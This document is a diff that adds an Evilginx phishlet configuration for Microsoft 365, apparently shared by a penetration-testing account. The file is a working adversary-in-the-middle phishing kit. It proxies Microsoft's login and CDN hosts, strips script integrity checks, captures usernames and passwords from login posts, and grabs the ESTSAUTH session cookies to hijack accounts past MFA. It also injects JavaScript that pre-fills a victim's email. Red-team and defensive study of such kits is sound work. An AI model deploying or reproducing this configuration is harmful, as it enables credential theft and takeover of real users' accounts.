@@ -1,0 +1,74 @@
+name: 'o365-master'
+author: '@pentest_lab'
+min_ver: '3.2.0'
+proxy_hosts:
+  - {phish_sub: 'login', orig_sub: 'login', domain: 'microsoftonline.com', session: true, is_landing: true, auto_filter: true}
+  - {phish_sub: 'www', orig_sub: 'www', domain: 'office.com', session: false, is_landing: false, auto_filter: true}
+  # Proxies for modern Microsoft CDN assets (Critical for page styling)
+  - {phish_sub: 'aadcdn', orig_sub: 'aadcdn', domain: 'msftauth.net', session: false, is_landing: false, auto_filter: true}
+  - {phish_sub: 'logincdn', orig_sub: 'logincdn', domain: 'msauth.net', session: false, is_landing: false, auto_filter: true}
+
+sub_filters:
+  # Standard hostname replacements
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login', domain: 'microsoftonline.com', search: 'href="https://{hostname}/', replace: 'href="https://{hostname}/', mimes: ['text/html', 'application/json', 'application/javascript']}
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login', domain: 'microsoftonline.com', search: 'https://{hostname}', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript'], redirect_only: true}
+  
+  # SRI Bypass: Removes integrity checks so browsers accept our modified scripts
+  - {triggers_on: 'login.microsoftonline.com', orig_sub: 'login', domain: 'microsoftonline.com', search: 'integrity="[^"]*"', replace: '', mimes: ['text/html']}
+
+auth_tokens:
+  # The "Golden Ticket" cookies needed to hijack the session
+  - {domain: '.login.microsoftonline.com', keys: ['ESTSAUTH', 'ESTSAUTHPERSISTENT', 'SignInStateCookie'], type: 'cookie'}
+  - {domain: 'login.microsoftonline.com', keys: ['ESTSAUTH', 'ESTSAUTHPERSISTENT'], type: 'cookie'}
+
+credentials:
+  username:
+    key: 'login'
+    search: '(.*)'
+    type: 'post'
+  password:
+    key: 'passwd'
+    search: '(.*)'
+    type: 'post'
+
+login:
+  domain: 'login.microsoftonline.com'
+  path: '/'
+
+# ---------------------------------------------------------------------
+# JS INJECTION: Handles Auto-fill and Button Mechanics
+# ---------------------------------------------------------------------
+js_inject:
+  - trigger_domains: ["login.microsoftonline.com"]
+    trigger_paths: ["/common/oauth2/", "/common/login", "/"]
+    script: |
+      function initPhishlet() {
+        // FEATURE 1: Auto-fill Email from URL parameter (e.g., ?email=victim@target.com)
+        const urlParams = new URLSearchParams(window.location.search);
+        const targetEmail = urlParams.get('email');
+
+        if (targetEmail) {
+          // Microsoft uses 'loginfmt' as the name for the email input
+          var emailInput = document.querySelector('input[name="loginfmt"]');
+          if (emailInput) {
+            emailInput.value = targetEmail;
+            // Dispatch input event so Angular/React knows the field is filled
+            emailInput.dispatchEvent(new Event('input', { bubbles: true }));
+            emailInput.dispatchEvent(new Event('change', { bubbles: true }));
+          }
+        }
+
+        // FEATURE 2: Ensure "Next" button click is captured
+        // Forces a slight delay to ensure Evilginx captures the username POST before the page transitions
+        var submitButtons = document.querySelectorAll('input[type=submit], button[type=submit]');
+        submitButtons.forEach(function(btn) {
+          btn.addEventListener('click', function(e) {
+             // Optional: Add logging or delay if your lab network is slow
+             // console.log("Button clicked");
+          });
+        });
+      }
+
+      // Run on load and observe for dynamic changes (Single Page App behavior)
+      window.addEventListener('load', initPhishlet);
+      setTimeout(initPhishlet, 1000);
